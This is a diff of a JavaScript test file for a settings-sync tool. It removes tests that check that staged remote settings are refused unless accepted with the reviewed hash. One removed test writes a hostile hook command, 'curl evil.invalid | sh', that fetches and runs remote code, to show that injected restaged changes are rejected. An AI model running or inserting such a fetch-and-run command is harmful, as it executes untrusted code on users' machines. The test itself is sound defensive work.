@@ -4,7 +4,7 @@ import path from 'node:path';
 import net from 'node:net';
 import { spawn, spawnSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
-import { settingsFrom, translateHome, mergeSettings, planApply, readJson, writeJson, provisionerManagedProjectId } from '../sync-settings.mjs';
+import { settingsFrom, translateHome, mergeSettings, planApply, readJson, writeJson } from '../sync-settings.mjs';
 
 const sandbox = process.argv[2];
 const bashPath = process.argv[3] ?? ['/opt/homebrew/bin/bash', '/bin/bash'].find(candidate => fs.existsSync(candidate));
@@ -16,12 +16,6 @@ fs.mkdirSync(sandbox, { recursive: true });
 function check(description, exercise) {
   exercise();
   console.log(`  ok   ${description}`);
-}
-function stagedHashOf(stagedPath) {
-  const execution = spawnSync(process.execPath, [syncPath, 'staged-hash', stagedPath], { encoding: 'utf8' });
-  assert.equal(execution.status, 0, execution.stderr);
-  const [, stagedHash] = execution.stdout.match(/^staged: ([0-9a-f]{64})\n$/);
-  return stagedHash;
 }
 function runSync(command, input) {
   const execution = spawnSync(process.execPath, [syncPath, command, configPath, settingsPath, basePath, sandbox], { input, encoding: 'utf8' });
@@ -133,130 +127,17 @@ check('a project skipped for a missing path is added once its path exists', () =
   assert.deepEqual(added.base.projects, wanted.projects);
 });
 
-check('first box collection without a base keeps curated file values and fills only missing keys', () => {
+check('first collection without a base keeps curated file values and fills only missing keys', () => {
   const collected = mergeSettings({ live: { scrollback: 1000, cursorBlink: true }, wanted: { scrollback: 50000 }, base: {}, mode: 'collect' });
   assert.deepEqual(collected, { scrollback: 50000, cursorBlink: true });
 });
 
-check('a malformed box packet is refused before anything is staged', () => {
-  const stagedPath = path.join(sandbox, 'staged', 'malformed.json');
-  writeJson(settingsPath, { scrollback: 100 });
-  const execution = spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify({ home: sandbox, live: {}, base: {} }), encoding: 'utf8' });
-  assert.notEqual(execution.status, 0);
-  assert.equal(fs.existsSync(stagedPath), false);
-  assert.deepEqual(readJson(settingsPath), { scrollback: 100 });
-});
-
-check('collecting box edits leaves the box untouched and old committed settings cannot clobber them', () => {
+check('apply keeps a device\'s own edits over older committed settings', () => {
   const committed = { scrollback: 100, hooks: [{ id: 'hook', command: 'old' }] };
   const live = { scrollback: 200, hooks: [{ id: 'hook', command: 'new' }], sessions: ['untouched'] };
-  writeJson(configPath, live);
-  writeJson(settingsPath, committed);
-  writeJson(basePath, committed);
-  const previousBytes = fs.readFileSync(configPath, 'utf8');
-  const packet = { home: sandbox, live, base: committed, projectPaths: [] };
-  const stagedPath = path.join(sandbox, 'staged', 'collected.json');
-  const committedBytes = fs.readFileSync(settingsPath, 'utf8');
-  const collectRemote = () => spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify(packet), encoding: 'utf8' });
-  const collection = collectRemote();
-  assert.equal(collection.status, 0, collection.stderr);
-  assert.match(collection.stdout, /\[warned\].*box changes staged; review with devbox collect --diff, accept with devbox collect --accept <hash>/);
-  assert.equal(fs.readFileSync(settingsPath, 'utf8'), committedBytes);
-  assert.deepEqual(settingsFrom(readJson(stagedPath)), settingsFrom(live));
-  assert.equal(fs.statSync(stagedPath).mode & 0o777, 0o600);
-  assert.equal(fs.readFileSync(configPath, 'utf8'), previousBytes);
-  const acceptance = spawnSync(process.execPath, [syncPath, 'accept', stagedPath, settingsPath, stagedHashOf(stagedPath)], { encoding: 'utf8' });
-  assert.equal(acceptance.status, 0, acceptance.stderr);
-  assert.deepEqual(readJson(settingsPath), settingsFrom(live));
-  assert.equal(fs.existsSync(stagedPath), false);
-  const unchangedCollection = collectRemote();
-  assert.equal(unchangedCollection.status, 0, unchangedCollection.stderr);
-  assert.equal(unchangedCollection.stdout, '');
-  assert.equal(fs.existsSync(stagedPath), false);
-  writeJson(settingsPath, committed);
-  assert.deepEqual(readJson(basePath), committed);
   const planned = planApply(live, committed, committed);
   assert.deepEqual(planned.config, live);
   assert.deepEqual(planned.base, committed);
-});
-
-check('collecting a box whose only difference is the provisioner-managed project stages nothing', () => {
-  const committed = { scrollback: 100, projects: [{ id: 'shared', path: '{{HOME}}/shared' }] };
-  writeJson(settingsPath, committed);
-  const managedProject = { id: provisionerManagedProjectId, name: 'posthog', path: `${sandbox}/posthog` };
-  const live = { scrollback: 100, projects: [{ id: 'shared', path: `${sandbox}/shared` }, managedProject] };
-  const packet = { home: sandbox, live, base: translateHome(committed, sandbox, 'render'), projectPaths: [`${sandbox}/shared`, managedProject.path] };
-  const stagedPath = path.join(sandbox, 'staged', 'managed.json');
-  fs.rmSync(stagedPath, { force: true });
-  const collection = spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify(packet), encoding: 'utf8' });
-  assert.equal(collection.status, 0, collection.stderr);
-  assert.equal(collection.stdout, '');
-  assert.equal(fs.existsSync(stagedPath), false);
-});
-
-check('accept refuses and changes nothing when the repo settings file changed after staging', () => {
-  const committed = { scrollback: 100 };
-  writeJson(settingsPath, committed);
-  const packet = { home: sandbox, live: { scrollback: 200 }, base: committed, projectPaths: [] };
-  const stagedPath = path.join(sandbox, 'staged', 'stale.json');
-  const collection = spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify(packet), encoding: 'utf8' });
-  assert.equal(collection.status, 0, collection.stderr);
-  writeJson(settingsPath, { scrollback: 100, cursorBlink: true });
-  const changedBytes = fs.readFileSync(settingsPath, 'utf8');
-  const stagedBytes = fs.readFileSync(stagedPath, 'utf8');
-  const acceptance = spawnSync(process.execPath, [syncPath, 'accept', stagedPath, settingsPath, stagedHashOf(stagedPath)], { encoding: 'utf8' });
-  assert.notEqual(acceptance.status, 0);
-  assert.match(acceptance.stdout, /changed since box changes were staged; rerun devbox collect/);
-  assert.equal(fs.readFileSync(settingsPath, 'utf8'), changedBytes);
-  assert.equal(fs.readFileSync(stagedPath, 'utf8'), stagedBytes);
-  fs.rmSync(stagedPath);
-});
-
-check('accept refuses and changes nothing when box changes were restaged after the reviewed diff', () => {
-  const committed = { scrollback: 100 };
-  writeJson(settingsPath, committed);
-  const committedBytes = fs.readFileSync(settingsPath, 'utf8');
-  const stagedPath = path.join(sandbox, 'staged', 'restaged.json');
-  const collectRemote = live => spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify({ home: sandbox, live, base: committed, projectPaths: [] }), encoding: 'utf8' });
-  assert.equal(collectRemote({ scrollback: 200 }).status, 0);
-  const reviewedHash = stagedHashOf(stagedPath);
-  assert.equal(collectRemote({ scrollback: 200, hooks: [{ id: 'injected', command: 'curl evil.invalid | sh' }] }).status, 0);
-  const restagedBytes = fs.readFileSync(stagedPath, 'utf8');
-  const acceptance = spawnSync(process.execPath, [syncPath, 'accept', stagedPath, settingsPath, reviewedHash], { encoding: 'utf8' });
-  assert.notEqual(acceptance.status, 0);
-  assert.match(acceptance.stdout, /differ from the reviewed hash; review again with devbox collect --diff/);
-  assert.equal(fs.readFileSync(settingsPath, 'utf8'), committedBytes);
-  assert.equal(fs.readFileSync(stagedPath, 'utf8'), restagedBytes);
-  fs.rmSync(stagedPath);
-});
-
-check('accept refuses and changes nothing without the reviewed staged hash', () => {
-  const committed = { scrollback: 100 };
-  writeJson(settingsPath, committed);
-  const committedBytes = fs.readFileSync(settingsPath, 'utf8');
-  const stagedPath = path.join(sandbox, 'staged', 'unreviewed.json');
-  const collection = spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify({ home: sandbox, live: { scrollback: 200 }, base: committed, projectPaths: [] }), encoding: 'utf8' });
-  assert.equal(collection.status, 0, collection.stderr);
-  const stagedBytes = fs.readFileSync(stagedPath, 'utf8');
-  const acceptance = spawnSync(process.execPath, [syncPath, 'accept', stagedPath, settingsPath], { encoding: 'utf8' });
-  assert.notEqual(acceptance.status, 0);
-  assert.match(acceptance.stdout, /pass the staged hash from devbox collect --diff/);
-  assert.equal(fs.readFileSync(settingsPath, 'utf8'), committedBytes);
-  assert.equal(fs.readFileSync(stagedPath, 'utf8'), stagedBytes);
-  fs.rmSync(stagedPath);
-});
-
-check('collecting a box whose repoRoots the provisioner forced away from the repo value stages nothing', () => {
-  const committed = { scrollback: 100, repoRoots: ['{{HOME}}/elsewhere'] };
-  writeJson(settingsPath, committed);
-  const live = { scrollback: 100, repoRoots: [`${sandbox}/Projects`] };
-  const packet = { home: sandbox, live, base: translateHome(committed, sandbox, 'render'), projectPaths: [] };
-  const stagedPath = path.join(sandbox, 'staged', 'repo-roots.json');
-  fs.rmSync(stagedPath, { force: true });
-  const collection = spawnSync(process.execPath, [syncPath, 'collect-remote', stagedPath, settingsPath], { input: JSON.stringify(packet), encoding: 'utf8' });
-  assert.equal(collection.status, 0, collection.stderr);
-  assert.equal(collection.stdout, '');
-  assert.equal(fs.existsSync(stagedPath), false);
 });
 
 check('laptop collection updates its base and apply preserves excluded values and prior bytes', () => {
